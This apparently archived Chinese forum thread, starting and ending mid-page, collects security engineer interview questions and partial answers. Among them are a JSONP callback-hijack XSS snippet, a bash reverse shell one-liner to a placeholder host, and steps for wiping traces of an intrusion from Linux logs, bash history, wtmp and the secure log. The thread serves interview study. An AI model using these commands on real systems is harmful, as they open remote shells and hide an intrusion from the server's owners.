+<pre><code>function wooyun(v){
+    alert(v.username);
+}
+&lt;/script&gt;
+&lt;script src="http://js.login.360.cn/?o=sso&amp;m=info&amp;func=wooyun"&gt;&lt;/script&gt;
+</code></pre>
+<p>Content-type不正确情况下，JSONP和Callback内容可定义可造成XSS。<br>
+JSONP和FLASH及其他的利用参照知道创宇的JSONP安全攻防技术。</p>
+<h2>PHP</h2>
+<h3>php中命令执行涉及到的函数</h3>
+<p>1，代码执行：eval()、assert()、popen()、system()、exec()、shell_exec()、passthru(),pcntl_exec(),call_user_func_array(),create_function()<br>
+2，文件读取：file_get_contents(),highlight_file(),fopen(),read file(),fread(),fgetss(), fgets(),parse_ini_file(),show_source(),file()等<br>
+3，命令执行：system(), exec(), shell_exec(), passthru() ,pcntl_exec(), popen(),proc_open()</p>
+<h3>安全模式下绕过php的disable fuction</h3>
+<p>DL函数，组件漏洞，环境变量。</p>
+<h3>PHP弱类型</h3>
+<p><code>==</code> 在进行比较的时候，会先将字符串类型转化成相同，再比较</p>
+<p>如果比较一个数字和字符串或者比较涉及到数字内容的字符串，则字符串会被转换成数值并且比较按照数值来进行</p>
+<p><code>0e</code>开头的字符串等于0</p>
+<h2>数据库</h2>
+<h3>各种数据库文件存放的位置</h3>
+<p>mysql:<code>/usr/local/mysql/data/</code> <code>C:\ProgramData\MySQL\MySQL Server 5.6\Data\</code><br>
+oracle:<code>$ORACLE_BASE/oradata/$ORACLE_SID/</code></p>
+<h2>系统</h2>
+<h3>如何清理日志</h3>
+<p>meterpreter: <code>clearev</code></p>
+<h3>入侵 Linux 服务器后需要清除哪些日志？</h3>
+<p>web日志，如apache的access.log,error.log。 直接将日志清除过于明显,一般使用sed进行定向清除</p>
+<p>e.g. sed -i -e ‘/192.169.1.1/d’</p>
+<p>history命令的清除，也是对~/.bash_history进行定向清除</p>
+<p>wtmp日志的清除，/var/log/wtmp</p>
+<p>登录日志清除 /var/log/secure</p>
+<h3>LINUX</h3>
+<h4>查看当前端口连接的命令有哪些？<code>netstat</code> 和 <code>ss</code> 命令的区别和优缺点</h4>
+<p><code>netstat -antp</code> <code>ss -l</code></p>
+<p>ss的优势在于它能够显示更多更详细的有关TCP和连接状态的信息，而且比netstat更快速更高效。</p>
+<h4>反弹 shell 的常用命令？一般常反弹哪一种 shell？为什么?</h4>
+<p><code>bash -i&gt;&amp;/dev/tcp/x.x.x.x/4444 0&gt;&amp;1</code></p>
+<h4>通过Linux系统的/proc目录 ，能够获取到哪些信息，这些信息可以在安全上有哪些应用？</h4>
+<p><code>ls /proc</code></p>
+<p>系统信息，硬件信息，内核版本，加载的模块，进程</p>
+<h4>linux系统中，检测哪些配置文件的配置项，能够提升SSH的安全性。</h4>
+<p><code>/etc/ssh/sshd___config</code><br>
+iptables配置</p>
+<h4>如何一条命令查看文件内容最后一百行</h4>
+<pre><code>tail -n 100 filename
+</code></pre>
+<h3>Windows</h3>
+<h4>如何加固一个域环境下的Windows桌面工作环境？请给出你的思路。</h4>
+<h2>密码学</h2>
+<h3>AES／DES的具体工作步骤</h3>
+<h3>RSA算法</h3>
+<p>加密:<br>
+$$<br>
+密文＝明文^EmodN<br>
+$$<br>
+RSA加密是对明文的E次方后除以N后求余数的过程</p>
+<p>$$<br>
+公钥＝(E,N)<br>
+$$<br>
+解密:</p>
+<p>$$<br>
+明文＝密文^DmodN<br>
+$$<br>
+$$<br>
+私钥＝(D,N)<br>
+$$<br>
+三个参数n,e1,e2</p>
+<p>n是两个大质数p,q的积</p>
+<h3>分组密码的加密模式</h3>
+<h3>如何生成一个安全的随机数？</h3>
+<p>引用之前一个学长的答案，可以通过一些物理系统生成随机数，如电压的波动、磁盘磁头读/写时的寻道时间、空中电磁波的噪声等。</p>
+<h3>SSL握手过程</h3>
+<p>建立TCP连接、客户端发送SSL请求、服务端处理SSL请求、客户端发送公共密钥加密过的随机数据、服务端用私有密钥解密加密后的随机数据并协商暗号、服务端跟客户端利用暗号生成加密算法跟密钥key、之后正常通信。<br>
+这部分本来是忘了的，但是之前看SSL Pinning的时候好像记了张图在脑子里，挣扎半天还是没敢确定，遂放弃。。。</p>
+<h3>对称加密与非对称加密的不同，分别用在哪些方面</h3>
+<h2>TCP/IP</h2>
+<h3>TCP三次握手的过程以及对应的状态转换</h3>
+<p>（1）客户端向服务器端发送一个SYN包，包含客户端使用的端口号和初始序列号x；<br>
+（2）服务器端收到客户端发送来的SYN包后，向客户端发送一个SYN和ACK都置位的TCP报文，包含确认号xx1和服务器端的初始序列号y；<br>
+（3）客户端收到服务器端返回的SYNSACK报文后，向服务器端返回一个确认号为yy1、序号为xx1的ACK报文，一个标准的TCP连接完成。</p>
+<h3>TCP和UDP协议区别</h3>
+<p>tcp面向连接,udp面向报文<br>
+tcp对系统资源的要求多<br>
+udp结构简单<br>
+tcp保证数据完整性和顺序，udp不保证</p>
+<h3>https的建立过程</h3>
+<ul>
+<li>客户端发送请求到服务器端</li>
+<li>服务器端返回证书和公开密钥，公开密钥作为证书的一部分而存在</li>
+<li>客户端验证证书和公开密钥的有效性，如果有效，则生成共享密钥并使用公开密钥加密发送到服务器端</li>
+<li>服务器端使用私有密钥解密数据，并使用收到的共享密钥加密数据，发送到客户端</li>
+<li>客户端使用共享密钥解密数据</li>
+<li>SSL加密建立</li>
+</ul>
+<h2>流量分析</h2>
+<h3>wireshark简单的过滤规则</h3>
+<p><strong>过滤ip</strong>:</p>
+<p>过滤源ip地址:<code>ip.src==1.1.1.1;</code>,目的ip地址:<code>ip.dst==1.1.1.1;</code></p>
+<p><strong>过滤端口</strong>:</p>
+<p>过滤80端口:<code>tcp.port==80</code>,源端口:<code>tcp.srcport==80</code>,目的端口:<code>tcp.dstport==80</code></p>
+<p><strong>协议过滤</strong>:</p>
+<p>直接输入协议名即可,如http协议<code>http</code></p>
+<p><strong>http模式过滤</strong>:</p>
+<p>过滤get/post包<code>http.request.mothod=="GET/POST"</code></p>
+<h2>防火墙</h2>
+<h3>简述路由器交换机、防火墙等网络设备常用的几个基础配置加固项，以及配置方法。</h3></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>9</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-04-13 18:32</time><a href="#p2" class="number">#2</a></div><div class="text"><p>深信服一面:</p>
+<ul>
+<li>了解哪些漏洞</li>
+<li>文件上传有哪些防护方式</li>
+<li>用什么扫描端口，目录</li>
+<li>如何判断注入</li>
+<li>注入有防护怎么办</li>
+<li>有没有写过tamper</li>
+<li>3306 1443 8080是什么端口</li>
+<li>计算机网络从物理层到应用层xxxx</li>
+<li>有没有web服务开发经验</li>
+<li>如何向服务器写入webshell</li>
+<li>有没有用过xss平台</li>
+<li>网站渗透的流程</li>
+<li>mysql两种提权方式（udf，？）</li>
+<li>常见加密方式xxx</li>
+<li>ddos如何防护</li>
+<li>有没有抓过包，会不会写wireshark过滤规则</li>
+<li>清理日志要清理哪些</li>
+</ul></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>6</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/36def9002549cb297fd4cce748bbd0fa887c9627.png" alt=""><a class="author" href="../../../archive.html?author=Hades">Hades</a><time class="stamp">2018-04-15 21:56</time><a href="#p3" class="number">#3</a></div><div class="text"><p>感谢分享:grin:😁😁</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p4" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-04-20 16:27</time><a href="#p4" class="number">#4</a></div><div class="text"><p>入侵 Linux 服务器后需要清除哪些日志？</p>
+<p>web日志，如apache的access.log,error.log。 直接将日志清除过于明显,一般使用sed进行定向清除</p>
+<p>e.g. sed -i -e ‘/192.169.1.1/d’</p>
+<p>history命令的清除，也是对~/.bash_history进行定向清除</p>
+<p>wtmp日志的清除，/var/log/wtmp</p>
+<p>登录日志清除 /var/log/secure</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p5" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(340 45% 37%)">T</span><a class="author" href="../../../archive.html?author=topyx">topyx</a><time class="stamp">2018-04-24 14:51</time><a href="#p5" class="number">#5</a></div><div class="text"><p>中间人攻击是一个（缺乏）相互认证的攻击；由于客户端与服务器之间在SSL握手的过程中缺乏相互认证而造成的漏洞</p>
+<p>防御中间人攻击的方案通常基于一下几种技术</p>
+<p>1.公钥基础建设PKI<br>
+使用PKI相互认证机制，客户端验证服务器，服务器验证客户端；上述两个例子中都是只验证服务器，这样就造成了SSL握手环节的漏洞，而如果使用相互认证的的话，基本可以更强力的相互认证</p>
+<p>2.延迟测试</p>
+<p>使用复杂加密哈希函数进行计算以造成数十秒的延迟；如果双方通常情况下都要花费20秒来计算，并且整个通讯花费了60秒计算才到达对方，这就能表明存在第三方中间人。</p>
+<p>3.使用其他形式的密钥交换形式</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p6" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(265 45% 37%)">C</span><a class="author" href="../../../archive.html?author=cpr">cpr</a><time class="stamp">2018-04-25 00:23</time><a href="#p6" class="number">#6</a></div><div class="text"><p>厉害，有没有关于腾讯面试的内容分享呢？</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p7" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-04-25 00:24</time><a href="#p7" class="number">#7</a></div><div class="text"><p>朋友腾讯面试中的一个问题</p>
+<aside class="quote">
+<div class="title"><a href="../../../t/topic/1117/index.html" rel="noopener noreferrer nofollow ugc">Akira:</a></div>
+<blockquote>
+<p>为什么aspx木马权限比asp大</p>
+</blockquote>
+</aside></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p6">↩ 回复 #6</a></div></article><article id="p8" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(265 45% 37%)">C</span><a class="author" href="../../../archive.html?author=cpr">cpr</a><time class="stamp">2018-05-09 13:15</time><a href="#p8" class="number">#8</a></div><div class="text"><p>谢谢,虽然已经凉了,哎…</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p7">↩ 回复 #7</a></div></article><article id="p9" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-05-27 20:41</time><a href="#p9" class="number">#9</a></div><div class="text"><hr>
+<ul>
+<li>你知道哪些能拿下一个网站的漏洞</li>
+<li>order by注入 limit注入 后面跟的函数有什么不同</li>
+<li>order by 含义</li>
+<li>sqlserver注入</li>
+<li>基于css的xss</li>
+<li>基于flash的xss原理</li>
+<li>过滤了单引号into outfile还能用吗</li>
+<li>除了script ,html事件之外还有哪些存在xss的地方</li>
+<li>iis拒绝服务原理</li>
+<li>ssrf除了探测主机外如何进一步进行攻击</li>
+<li>uname -a '-a’参数可控如何执行多条指令</li>
+</ul>
+<hr>
+<p>mysql mssql 注入原理，分类，<br>
+再细问一下盲注，<br>
+文件上传包含分类原理，<br>
+csrf 和xss原理分类，<br>
+上面几个也都问了防御方法的。<br>
+ssrf xxe 一些细节，绕waf ，平常渗透测试流程</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p10" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-05-30 22:15</time><a href="#p10" class="number">#10</a></div><div class="text"><p>某互联网公司校园招聘安全工程师（渗透&amp;运维）</p>
+<p>技术面试题</p>
+<p>技术面试题分为5类：web渗透、Android逆向、系统漏洞、网络系统数据库基础知识、开发与代码设计。（答案仅供参考，回答内容大致正确即可）</p>
+<p>一．Web渗透</p>
+<p>1.SQL注入的成因、代码层防御方式</p>
+<ol start="2">
+<li>
+<p>XSS的成因、代码层防御方式、写出3条xsspayload：</p>
+</li>
+<li>
+<p>Jsonp劫持漏洞的原理、利用方式、防御方法</p>
+</li>
+</ol>
+<p>4.XXE漏洞的原理、危害、防御方法</p>
+<p>5.你渗透时利用哪些漏洞get shell，请说明利用方式或写出利用命令，例如：SQL注入、文件包含、文件上传、命令执行、后台getsehll等。</p>
+<p>6.提供白帽子ID，你在SRC、补天、盒子、乌云等都提交了哪些高中危漏洞，说说挖这些漏洞的方法。</p>
+<p>7.请说明电商系统的加车、下单、支付过程中，常见的逻辑漏洞有哪些，如何挖掘？</p>
+<p>8.APP常见任意密码重置漏洞的挖掘方法：</p>
+<p>9.你挖掘过哪些逻辑漏洞，请说明挖洞方法：</p>
+<p>10.SSRF漏洞的成因、利用方法、防御方式</p>
+<p>11.你挖掘过哪些APP的web漏洞（非逆向），如何挖掘的？</p>
+<p>12.你利用的过的通用漏洞有哪些？包括CMS、web中间件、操作系统、DB等。</p>
+<p>13.什么是同源策略，有什么作用？同源策略中Access-Control-Allow-Origin的作用是什么？</p>
+<p>14.CSRF的成因、利用方式、哪些功能容易有CSRF，防御方法：</p>
+<p>15.说明挖掘Web漏洞的流程和思路，是当完成信息收集之后，开始挖洞的思路。</p>
+<p>16.获取Web shell后，是否做过内网渗透，你用哪些正向代理、反向代理工具，这些工具如何使用？</p>
+<p>17.写出Mysql导出php一句话木马的命令？</p>
+<p>二．Android逆向：</p>
+<ol>
+<li>
+<p>简述Android root 或者 苹果越狱 的原理。</p>
+</li>
+<li>
+<p>说明挖掘Android APP漏洞的流程和思路，是当完成信息收集之后，开始挖洞的思路。</p>
+</li>
+<li>
+<p>Android逆向使用哪些工具？ 逆向后的Smali代码你关注哪些代码？</p>
+</li>
+</ol>
+<p>三．操作系统漏洞</p>
+<ol>
+<li>说说内存溢出漏洞原理、内存泄露的原理。创建的内存溢出、内存泄露漏洞有哪些？</li>
+</ol>
+<p>2.Redis挖矿，是利用了哪些漏洞，利用方法，如何修复？</p>
+<ol start="3">
+<li>Linux反弹shell的方法和命令</li>
+</ol>
+<p>4.简述MSF的使用，你用MSF做过什么？MSF如何进行永恒之蓝攻击，说set配置过程。</p>
+<p>5.MSF如何生成一个Windows或Linux反弹木马？如何等待连接？说说配置过程。</p>
+<p>6.Windows系统常见信息收集命令？</p>
+<p>7.Linux系统常见信息收集命令。</p>
+<p>8.Windows、Linux操作系统、Mysql数据库提权方法。</p>
+<p>9.内网主机都在AD里，在大批机器还没有完成打补丁的前提下，如何缓解MS-17-010勒索蠕虫？<br>
+四、安全运维：网络系统数据库基础知识</p>
+<ol>
+<li>
+<p>主流带宽消耗型DDOS攻击方式有哪些；目前最常用的DDOS是那种？利用了什么协议？如何缓解或防御？</p>
+</li>
+<li>
+<p>Linux 主机如何缓解DDOS攻击？</p>
+</li>
+<li>
+<p>TCP 3次握手的过程。网络OSI 七层模型。</p>
+</li>
+</ol>
+<p>4.考察常见Linux系统管理命令。</p>
+<p>5.ARP欺骗的原理，如何防御APR欺骗。</p>
+<p>6.简述Mysql、Redis、MongoDB的区别和用途。</p>
+<p>六、开发、代码审计</p>
+<p>1.PHP代码审计中如何审计XSS漏洞，关注哪些代码？</p>
+<p>2.你用Python做过哪些工具、爬虫、说说你的系统设计思路？</p>
+<p>3.主要关注：php开发能力、Python开发能力、Java能力。</p>
+<p>4.代码审计过哪些开源CMS等系统，审计了发现哪些已知的漏洞？</p>
+<p>5.你通过哪些开源的系统，在开源基础上又实现了什么功能？</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p11" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2018-07-26 17:55</time><a href="#p11" class="number">#11</a></div><div class="text"><p><a href="https://github.com/SecYouth/sec-jobs/" rel="noopener noreferrer nofollow ugc">https://github.com/SecYouth/sec-jobs/</a><br>
+一个号称信息安全实习和校招的面经、真题和资料 减少安全选手找实习/工作的痛苦，不过有6个月没更新了</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p12" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/1/1d94eadcb676890d9ff850deb4a078fbf7a649a6.jpeg" alt=""><a class="author" href="../../../archive.html?author=jnnnnns">jnnnnns</a><time class="stamp">2018-08-19 09:58</time><a href="#p12" class="number">#12</a></div><div class="text"><p>这个帖子值100w</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p13" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/f/f5fa588220f5d69990903ef54cb5e584459b35f0.jpeg" alt=""><a class="author" href="../../../archive.html?author=Fake">Fake</a><time class="stamp">2018-11-04 22:26</time><a href="#p13" class="number">#13</a></div><div class="text"><p>说说shiro反序列化<br>
+CSRF的referrer绕过方法<br>
+SSRF的  DNS rebind 绕过、修复</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p14" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-11-12 10:22</time><a href="#p14" class="number">#14</a></div><div class="text"><p>CSRF referer验证好像只有旧版ie浏览器可以绕过?</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p13">↩ 回复 #13</a></div></article><article id="p15" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/04273f1a7679372818acc2a81fd7236258b8664f.jpg" alt=""><a class="author" href="../../../archive.html?author=Transs">Transs</a><time class="stamp">2019-04-24 20:30</time><a href="#p15" class="number">#15</a></div><div class="text"><ul>
+<li>CSRF除了验证refer字段之外的修复方法.</li>
+<li>会话重放添加时间戳的时间验证范围.</li>
+</ul></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p16" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/c/c7c54ffd441de5d7726e64952686adf2ef37e7c2.jpeg" alt=""><a class="author" href="../../../archive.html?author=An0n7m">An0n7m</a><time class="stamp">2019-05-30 09:45</time><a href="#p16" class="number">#16</a></div><div class="text"><p>XSS和CSRF在利用上的核心区别</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p18" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-04-19 18:24</time><a href="#p18" class="number">#18</a></div><div class="text"><p>1.redis的端口是哪一个？</p>
+<p>2.redis拿下服务器权限的几种方法？</p>
+<p>3.redis写shell的过程，经过了哪些操作？</p>
+<p>4.redis反弹shell的原理是啥？</p>
+<p>5.windows redis如何拿下shell？</p>
+<p>6.redis在linux下如何写入公钥？</p>
+<p>7.redis写公钥和写crontab根据不同系统和不同情况都不是非常通用，有没有通用的方法？</p>
+<p>8.redis如何导出全部数据？</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p19" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-05-05 19:34</time><a href="#p19" class="number">#19</a></div><div class="text"><p>某天遇到了这样一个面试题，服务器被植入webshell，如何知道黑客通过webshell都做了什么<br>
+其实是三个问题，怎么进来的，什么时间进来的，都做了什么</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p20" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/4/48c64385494073faf37a3e6ea7f1e42c554b6b40.jpeg" alt=""><a class="author" href="../../../archive.html?author=Grey">Grey</a><time class="stamp">2020-05-05 19:41</time><a href="#p20" class="number">#20</a></div><div class="text"><p>可以用find命令。<br>
+查找最后一次网站代码更新以后的文件。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p19">↩ 回复 #19</a></div></article><article id="p21" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/5/5a9690490be521029a4ec1da66159252bd13afa4.jpeg" alt=""><a class="author" href="../../../archive.html?author=epicccal">epicccal</a><time class="stamp">2020-05-05 20:58</time><a href="#p21" class="number">#21</a></div><div class="text"><p>我感觉哈 , 除了 <strong>查文件,查日志</strong> 等经典的方法外 , 如果范围大一点 , <strong>是否可以去询问客户业务系统中有没有 全流量 / EDR 等设备 , 然后通过查看这些监测设备的告警信息来确定黑客攻击的时间与执行的命令呢?</strong></p>
+<p>最近我在用全流量设备 , 这种情况也遇到了不少次 . 通过对攻击IP地址进行关联分析 . 构建 KillChain 模型等 , 还是很有可能还原出攻击者的攻击路径的 . 并且通过分析pcap数据包 , 也有可能解析出攻击者执行的命令 .</p>
+<p><strong>自从等保2.0以来 , 企业中也应该都会有这些安全设备的 , 感觉这个点可以作为一个非技术角度的回答思路 .</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p19">↩ 回复 #19</a></div></article><article id="p22" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-06-07 20:39</time><a href="#p22" class="number">#22</a></div><div class="text"><ul>
+<li>谈谈你搞安全的经验，做过什么项目</li>
+<li>打过什么CTF比赛，拿过那些奖</li>
+<li>讲讲你的渗透思路</li>
+<li>sql注入，xxe，ssrf(实话讲真没听过)，csrf，xss，绕waf</li>
+<li>java的xxe和php的xxe有什么区别(凉了，没仔细看过)</li>
+<li>有没有挖过0day，什么类型的，怎么挖的</li>
+<li>最近有没有跟进最新的漏洞，和我讲讲</li>
+<li>编码能力怎么样，会什么语言，平时有写过exp吗，java怎么样，php怎么样</li>
+<li>平时应急响应做的多吗？</li>
+<li>会逆向吗？逆向样本什么的，linux，windows(我其实很慌也只是你想过一点的，如实回答)</li>
+<li>红蓝对抗怎么样</li>
+<li>期待薪资是多少</li>
+<li>还有什么要问的</li>
+</ul></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p23" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-06-08 23:10</time><a href="#p23" class="number">#23</a></div><div class="text"><h1>狗东一面(算是过了)：</h1>
+<ul>
+<li>介绍一下你自己</li>
+<li>渗透测试流程，有没有打过内网</li>
+<li>sql注入，报错</li>
+<li>xss，反射性，dom型，怎么利用</li>
+<li>redis未授权都会哪几种</li>
+<li>应急响应能力怎么样，处置流程思路</li>
+<li>无态势感知，安全设备，怎样手动发现shiro反序列化漏洞进来都攻击</li>
+<li>平时有分析研究漏洞吗，编写exp，熟悉什么开发语言</li>
+<li>hook了解吗</li>
+<li>attck了解吗 。了解到什么程度，用应用过吗</li>
+</ul></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p22">↩ 回复 #22</a></div></article><article id="p24" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-07-03 15:50</time><a href="#p24" class="number">#24</a></div><div class="text"><h1>A-Team一面</h1>
+<p>介绍了一下他们部门A-Team都干啥啥的，然后就开始面试</p>
+<ul>
+<li>是应届还是校招</li>
+<li>在职吗还是</li>
+<li>jsonp原理，防御，怎么利用的，什么位置什么功能点</li>
+<li>cors原理，防御，怎么利用</li>
+<li>通源策略，然后让我举了个例子</li>
+<li>sql注入5.0之前和5.0之后有什么区别</li>
+<li>sql注入写shell条件</li>
+<li>csrf原理，防御，利用</li>
+<li>csrf防御为什么要check refer字段</li>
+<li>xss分为几种类型，具体是什么</li>
+<li>dom型原理</li>
+<li>xss蠕虫</li>
+<li>怎么手动判断一个网站是用的什么操作系统(不用工具)</li>
+<li>常见的请求方式有哪些</li>
+<li>get和head请求有什么区别</li>
+<li>常用的扫描器用过那些？有他们也会用get或者head  (  其实这不知道他要问啥，扫描器原理吗，还是又是get和head的区别，反正不知道)</li>
+<li>refer字段是干啥的</li>
+</ul>
+<hr>
+<p>总体来说偏基础，偏外网这块，内网啥都没问，他说后续有同事会专门面内网这块，，，我就有点迷了</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p23">↩ 回复 #23</a></div></article><article id="p25" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2020-07-03 16:14</time><a href="#p25" class="number">#25</a></div><div class="text"><h1>某国企面试</h1>
+<p>他们这岗位是偏向于APT研究的，我面的岗位也是安全研究</p>
+<h2>开始面试</h2>
+<hr>
+<p>因为我的简历</p>
+<pre><code>应急响应&amp;样本分析&gt;渗透&gt;蓝队&gt;红队 
+</code></pre>
+<ul>
+<li>介绍他们部门是干啥的，未来工作内容是啥，业务场景是啥</li>
+<li>看你应急做的嘛，你举一个你的应急场景(我举的是勒索病毒)</li>
+<li>你是如何发现攻击者是从弱口令进来的</li>
+<li>你拿到勒索病毒样本有没有进行过样本分析</li>
+<li>你是如何做的样本分析，思路是什么</li>
+<li>如何用linuxgdb分析一个简单样本</li>
+<li>再举一个你的其他应急的例子(我举的是挖矿病毒)</li>
+<li>日志你看的是什么日志，web服务器日志嘛</li>
+<li>有一些命令被替换了，你如何发现</li>
+<li>rpm有个参数就可以校验命令是否被替换，你知道是啥嘛</li>
+<li>有做过APT相关的研究嘛，其实他就想问安全研究功底怎么样</li>
+<li>让我讲讲如何分析windows，linux，web一些常见的漏洞的</li>
+<li>讲讲你从内网突破到内网漫游的思路</li>
+<li>你是如何横向的</li>
+<li>IPC了解过嘛，他是怎么横向的</li>
+<li>权限提升windows，linux你都用过什么操作</li>
+<li>你是如何执行命令的(这问题，他一问我我就蒙了，他要问啥，然后想了又想可能是在隐匿攻击，就是dns隧道，icmp隧道啥的）<br>
+后边还问啥了，记不清了</li>
+</ul>
+<hr>
+<p>三天之后有个视频面，应该是四面了，到他们领导那了</p>
+<ul>
+<li>大领导问，哪的人的啊，什么时候毕业，有女朋友嘛，现在住在哪</li>
+<li>为什么从你上家公司离职</li>
+<li>你之前是做安全服务现在为什么转安全研究</li>
+<li>安全研究你还有什么不足的地方嘛</li>
+<li>你之前是做的区块链的，爬虫这块是什么回事</li>
+<li>你都复现过智能合约的什么漏洞</li>
+<li>薪资这块怎么想的</li>
+</ul>
+<hr>
+<p>领导说，小伙还是不错的，但是能力还有些距离，后续可以在我们平台继续深化，打牢一下，薪资你和我们X工谈把</p>
+<hr>
+<p>最后，因为学历问题，说只能和我签外包</p>
+<pre><code>我刚和人力确认了下 专科的同学入职这边也是走的劳务合同 就是和派遣公司签 这个不知道你能不能接受……
+</code></pre>
+<p>我靠，耽误我时间啊，当时不是说可以放宽嘛</p>
+<h2>这一个月面试，我碰到很多类似这样的企业，，，所以大家在后续找工作一定要问清楚，劳动合同签的是主体企业还是劳动派遣公司，不要想着公司可以按照主体企业给你福利待遇，那是不可能的，你签的是哪个公司你的福利待遇，薪资，晋升就是哪个公司说了算，真tm恶心</h2>
+<h3>假如说你签了个劳务派遣公司，前途渺茫，是你工作经验有了，但是晋升什么的都得不到</h3></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span><a class="navlink" href="#p24">↩ 回复 #24</a></div></article><article id="p26" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/65d2b399e7f85827e1b1eca45936a4fbbe06194c.jpeg" alt=""><a class="author" href="../../../archive.html?author=godking">godking</a><time class="stamp">2020-07-06 00:26</time><a href="#p26" class="number">#26</a></div><div class="text"><h2>知道创宇</h2>
+<ul>
+<li>
+<p>sql注入的原理</p>
+</li>
+<li>
+<p>SQL注入中outfile和dumpfile有什么区别，udf提权有什么限制</p>
+<ul>
